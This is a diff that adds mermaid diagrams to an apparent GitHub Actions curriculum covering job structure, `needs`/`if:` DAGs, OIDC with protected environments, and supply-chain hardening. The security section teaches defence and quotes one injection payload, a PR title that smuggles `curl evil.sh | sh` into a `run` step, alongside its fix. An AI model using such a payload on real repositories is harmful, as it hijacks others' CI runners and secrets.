@@ -10,6 +10,15 @@ GitHub Actions is GitHub's built-in automation platform. A workflow is a YAML fi
 
 Every workflow lives in `.github/workflows/` and is a single YAML file. Inside it, you declare one or more jobs; inside each job, you declare one or more steps. A `run` step executes a shell command directly on the runner; a `uses` step hands off to a pre-built action (like `actions/checkout`) that encapsulates its own logic. Because jobs run on separate, freshly provisioned machines by default, they start in parallel and share nothing — understanding this is the foundation for everything that follows.
 
+```mermaid
+flowchart TD
+    W["Workflow file<br/>.github/workflows/*.yml"] --> J1["Job: greet<br/>(runner A)"]
+    W --> J2["Job: checkout<br/>(runner B)"]
+    J1 --> S1["Step: run<br/>shell command"]
+    J2 --> S2["Step: uses<br/>actions/checkout"]
+```
+*Jobs fan out to separate machines; steps within a job run in order on the same one.*
+
 **Handle:** Write a hand-authored workflow from an empty file (no template) that has two jobs — one that prints a greeting with a `run` step and one that checks out the repo with `actions/checkout` — push it, and narrate from the Actions tab logs exactly which step did what and that the two jobs ran on different machines.
 
 ---
@@ -39,6 +48,14 @@ When a job runs, GitHub provisions a fresh virtual machine matched to your `runs
 **Cluster:** Sequencing jobs with `needs` to form a DAG; sharing job-level outputs across jobs; the `if:` conditional with expressions and functions (`success()`, `failure()`, `always()`, `cancelled()`); status check functions and short-circuiting; concurrency groups to cancel superseded runs; `fail-fast` vs `continue-on-error`; understanding that `needs` creates ordering while parallelism is the default.
 
 `needs: [build]` makes a job wait for another to finish successfully before starting — chaining these creates a directed acyclic graph (DAG) of dependencies. A job can expose outputs (declared under `outputs:` and populated from step outputs), and downstream jobs consume them via `needs.<job>.outputs.<name>`. The `if:` key on a job or step lets you gate execution: `if: success()` is the implicit default, but you can also run cleanup steps with `if: always()` or handle failures explicitly. Concurrency groups let you declare that only one run of a given key should proceed at a time, automatically cancelling the in-progress run when a new one arrives — invaluable for preventing stacked deploys on the same branch.
+
+```mermaid
+flowchart TD
+    B["build<br/>exposes output"] --> T["test"]
+    T -->|"success() AND ref == main"| D["deploy<br/>consumes build's output"]
+    T -->|"else"| X["deploy skipped"]
+```
+*`needs` orders the DAG; `if:` gates whether the next node runs at all.*
 
 **Handle:** Build a three-job pipeline (`build → test → deploy`) where `deploy` runs only if `test` succeeded AND the ref is `main`, `build` exposes a job output that `deploy` consumes, and a concurrency group cancels any in-progress run when a new commit lands on the same branch — then prove each gate by triggering passing and failing scenarios.
 
@@ -80,6 +97,23 @@ When the same build-and-lint sequence appears in five workflows, you have two to
 
 Storing a long-lived cloud API key as a GitHub secret is a liability — if it leaks, it works until you rotate it. OIDC solves this: GitHub can mint a short-lived signed JWT that identifies the workflow run by repo, branch, and environment; your cloud provider (AWS, GCP, Azure) can be configured to trust this JWT and exchange it for temporary credentials scoped to exactly what you need. The workflow only needs `id-token: write` permission and a step that performs the exchange. Deployment environments add another layer: you define an environment (e.g., `production`), attach protection rules (required reviewers, branch restrictions), and scope secrets to that environment — a deploy job that references the environment will pause for approval before it can proceed and before any environment secrets are exposed.
 
+```mermaid
+sequenceDiagram
+    participant Job as Deploy job
+    participant Env as production environment
+    participant GH as GitHub OIDC provider
+    participant Cloud as Cloud provider
+
+    Job->>Env: request to run against production
+    Env-->>Job: pause, wait for required reviewer
+    Env-->>Job: approved
+    Job->>GH: request short-lived JWT (id-token, write)
+    GH-->>Job: signed JWT (repo, branch, environment claims)
+    Job->>Cloud: exchange JWT for temporary credentials
+    Cloud-->>Job: scoped, short-lived credentials
+```
+*No long-lived key ever sits in the repo, and nothing proceeds until a human approves.*
+
 **Handle:** Configure a protected `production` environment with a required reviewer, wire a deploy job to that environment, and replace a stored cloud secret with an OIDC token exchange (`id-token: write` plus a cloud-side trust policy scoped to the environment) — then trigger a deploy and show it pausing for approval before assuming cloud credentials with no long-lived key stored anywhere.
 
 ---
@@ -89,6 +123,14 @@ Storing a long-lived cloud API key as a GitHub secret is a liability — if it l
 **Cluster:** Third-party actions as executable supply-chain risk; pinning actions to a full commit SHA rather than a mutable tag; the script-injection class of bug from interpolating untrusted `${{ }}` input into `run` blocks and the env-indirection fix; `pull_request_target` and write-token pitfalls on fork PRs; least-privilege defaults at the org level; self-hosted runner risks (persistent state, untrusted code from public forks) and isolation/ephemerality strategies; auditing and restricting which actions an org allows.
 
 `uses: some-action/tool@v3` pins to a tag, and tags are mutable — a compromised maintainer can push malicious code to that tag and your workflow will execute it on next run. Pinning to a full commit SHA (`@abc1234...`) makes the reference immutable. Script injection is subtler: if you write `run: echo "${{ github.event.pull_request.title }}"` and an attacker names their PR `"; curl evil.sh | sh #"`, you've handed them code execution on your runner. The fix is to pass untrusted values through environment variables (`env: TITLE: ${{ ... }}` then `echo "$TITLE"`) so the shell never parses them as code. Self-hosted runners persist state between runs unless you actively ephemeralize them, and on public repos any fork PR can trigger workflows that run on your infrastructure — combining these is a serious exposure.
+
+```mermaid
+flowchart TD
+    A["Untrusted value<br/>(e.g. PR title)"] --> Q{"Where does it land?"}
+    Q -->|"interpolated directly into run: ${{ ... }}"| Bad["Shell parses attacker text as code<br/>code execution on runner"]
+    Q -->|"passed via env: then $VAR in run:"| Good["Shell treats it as an inert string"]
+```
+*Same untrusted input, but only one path lets the shell interpret it as commands.*
 
 **Handle:** Audit a workflow for three vulnerability classes — a tag-pinned third-party action (repin to a full SHA), an untrusted input interpolated directly into a `run` step (refactor to pass it through `env`), and an over-broad `permissions`/`pull_request_target` combination — fix all three, and write up why a self-hosted runner would change your threat model.
 
